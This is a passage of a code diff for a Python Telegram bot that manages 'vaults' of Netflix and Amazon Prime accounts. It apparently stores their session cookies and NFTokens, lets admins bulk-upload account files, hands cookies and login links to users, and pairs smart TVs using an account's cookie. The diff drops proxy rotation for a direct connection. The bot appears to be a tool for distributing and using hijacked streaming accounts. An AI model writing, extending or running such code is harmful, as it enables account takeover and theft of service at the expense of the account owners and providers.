         payload = item.get("cookie", "")
-        if item.get("nftoken"):
-            payload += "\n\nNFToken:\n" + item["nftoken"]
+        if token:
+            payload += "\n\nNFToken:\n" + token
         send_message(chat_id, "<pre>%s</pre>" % esc(payload))
-        link = ("https://www.netflix.com/login" if svc == "nf"
-                else "https://www.amazon.com/gp/video/settings")
-        send_message(chat_id, "🔗 %s" % link,
-                     [[{"text": "⬅️ Back", "callback_data": "a|%s|%d" % (svc, idx)}]],
-                     preview=True)
+
+        links = nf_links(token) if svc == "nf" else [
+            "https://www.amazon.com/gp/video/settings"]
+        send_message(chat_id, "🔗 <b>Links</b>\n" + "\n".join(
+            "▸ %s" % l for l in links),
+            [[{"text": "⬅️ Back", "callback_data": "a|%s|%d" % (svc, idx)}]], preview=True)
     elif kind == "t":
         svc = parts[1]
         idx = int(parts[2]) if len(parts) > 2 and parts[2].isdigit() else 0
@@ -1289,12 +1314,12 @@ def on_message(msg):
             cmd_help(chat_id)
         elif cmd == "netflix":
             PENDING.setdefault(chat_id, {})["svc"] = "nf"
-            send_message(chat_id, "🔴 Netflix selected. Send .txt / .zip / .rar."
-                         if is_admin(chat_id) else "🔴 Netflix selected. Browsing only.")
+            send_message(chat_id, "🔴 Netflix selected. 📤 Send .txt / .zip / .rar."
+                         if is_admin(chat_id) else "🔴 Netflix selected. 🔒 Browsing only.")
         elif cmd == "prime":
             PENDING.setdefault(chat_id, {})["svc"] = "pv"
-            send_message(chat_id, "🔵 Prime selected. Send .txt / .zip / .rar."
-                         if is_admin(chat_id) else "🔵 Prime selected. Browsing only.")
+            send_message(chat_id, "🔵 Prime selected. 📤 Send .txt / .zip / .rar."
+                         if is_admin(chat_id) else "🔵 Prime selected. 🔒 Browsing only.")
         elif cmd == "accounts":
             send_message(chat_id, "📂 Choose a vault:", [[
                 {"text": "🔴 Netflix", "callback_data": "v|nf|all|0"},
@@ -1325,7 +1350,7 @@ def on_message(msg):
             send_message(chat_id, "❌ Account vanished.")
             return
         send_message(chat_id, "📺 Pairing <code>%s</code>…" % esc(text))
-        result = pair_smart_tv(items[idx].get("cookie", ""), text, next_proxy())
+        result = pair_smart_tv(items[idx].get("cookie", ""), text)
         if result.get("success"):
             send_message(chat_id, "✅ TV activated with <code>%s</code>." % esc(text))
         else:
@@ -1348,7 +1373,7 @@ def set_commands():
 
 
 def main():
-    load_proxies()
+    log("threads: %d | direct connection" % THREADS)
     me = api("getMe") or {}
     log("bot up: @%s" % me.get("username"))
     set_commands()
